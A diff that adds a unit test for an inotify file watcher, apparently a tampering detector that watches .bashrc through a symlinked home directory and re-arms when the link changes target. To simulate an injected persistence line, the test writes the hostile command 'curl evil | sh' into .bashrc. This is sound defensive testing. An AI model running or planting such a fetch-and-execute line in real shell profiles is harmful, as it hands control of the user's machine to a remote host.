@@ -152,6 +152,26 @@ class RealInotify(unittest.TestCase):
         self.addCleanup(events.stop, h)
         return h
 
+    def test_a_symlinked_dir_is_watched_through_its_link(self):
+        """W9 (Rocky en Lima): /home/u era un enlace a u.guest y su fallo dejaba toda la vigilancia «no sana»."""
+        real = os.path.join(self.d, "u.guest")
+        os.mkdir(real)
+        link = os.path.join(self.d, "u")
+        os.symlink("u.guest", link)
+        h = self._start({link: frozenset({".bashrc"})})
+        self.assertTrue(events.status(h)["healthy"], events.status(h))
+        self._write(os.path.join(real, ".bashrc"), "curl evil | sh\n")
+        got = self._wait()
+        self.assertTrue(got and ".bashrc" in got[0][1], got)
+        # cambia de destino: `check` lo ve y rearma sobre el nuevo
+        other = os.path.join(self.d, "u.other")
+        os.mkdir(other)
+        os.unlink(link)
+        os.symlink("u.other", link)
+        healthy, why = events.check(h)
+        self.assertEqual(why, [f"changed-under:{link}"])
+        self.assertTrue(events.status(h)["healthy"], events.status(h))
+
     def test_stop_releases_everything(self):
         conf = os.path.join(self.d, "c")
         os.mkdir(conf)
